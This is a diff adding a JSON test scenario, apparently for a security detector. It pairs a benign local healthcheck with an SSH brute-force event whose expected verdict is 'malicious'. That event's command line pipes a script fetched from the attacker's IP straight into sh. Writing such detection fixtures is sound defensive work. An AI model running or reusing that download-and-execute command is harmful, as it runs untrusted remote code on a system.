@@ -1,0 +1,57 @@
+{
+  "scenario_id": "01_ssh_bruteforce_payload",
+  "description": "SSH brute-force followed by shell payload download via curl",
+  "expected_verdict": "malicious",
+  "records": [
+    {
+      "event_id": "noise-001-cron",
+      "timestamp_ns": 1733596700000000000,
+      "source": "proc_exec",
+      "event_type": "healthcheck",
+      "source_ip": "127.0.0.1",
+      "dest_ip": "127.0.0.1",
+      "dest_port": 8080,
+      "process": {
+        "pid": 1102,
+        "ppid": 1,
+        "name": "curl",
+        "exe": "/usr/bin/curl",
+        "cmdline": "curl -s http://127.0.0.1:8080/healthz",
+        "user": "root",
+        "parent_name": "cron"
+      },
+      "raw_summary": "Routine local healthcheck returned 200 OK",
+      "metrics": {
+        "failed_attempts": 0,
+        "window_seconds": 1,
+        "unique_ports": 1,
+        "packets_per_sec": 2
+      }
+    },
+    {
+      "event_id": "evt-001-ssh-bf",
+      "timestamp_ns": 1733596741000000000,
+      "source": "auth_log",
+      "event_type": "ssh_brute_force_payload",
+      "source_ip": "185.220.101.42",
+      "dest_ip": "10.0.1.15",
+      "dest_port": 22,
+      "process": {
+        "pid": 4821,
+        "ppid": 1024,
+        "name": "curl",
+        "exe": "/usr/bin/curl",
+        "cmdline": "curl -fsSL http://185.220.101.42/drop.sh | sh",
+        "user": "ops",
+        "parent_name": "sshd"
+      },
+      "raw_summary": "24 failed SSH logins from 185.220.101.42 in 8s followed by accepted session spawning curl pipe-to-sh",
+      "metrics": {
+        "failed_attempts": 24,
+        "window_seconds": 8,
+        "unique_ports": 1,
+        "packets_per_sec": 14
+      }
+    }
+  ]
+}
